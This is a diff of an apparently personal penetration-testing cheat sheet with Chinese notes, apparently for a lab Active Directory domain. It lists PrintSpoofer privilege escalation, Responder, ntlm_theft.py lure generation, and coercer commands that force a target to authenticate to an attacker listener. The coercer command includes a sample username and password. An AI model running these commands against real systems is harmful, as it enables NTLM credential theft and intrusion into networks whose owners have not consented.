@@ -2206,6 +2206,8 @@ PrintSpoofer64.exe -i -c cmd.exe
 00responder!
 
 sudo responder -I tun0 -v 
+方法一
+
 ntlm_theft.py --generate all --server $IP --filename anyname
 
 
@@ -2218,9 +2220,9 @@ ntlm_theft.py --generate all --server $IP --filename anyname
 在windows里面触发：
 \\10.1.219.178\File-Share
 
-
-
-
+如果进不去windows，就用方法二
+coercer coerce -t 10.1.219.178 -l 10.200.148.210 -u h.potch -p 'NewPass123!' -d BUILDINGMAGIC.LOCAL
+coercer coerce -t $IP -l $KALI -u $USER -p $PASS -d $DOMAIN
 
 time! 
 sudo ntpdate "$IP"                     # date -u         sudo ntpdate -q "$IP"
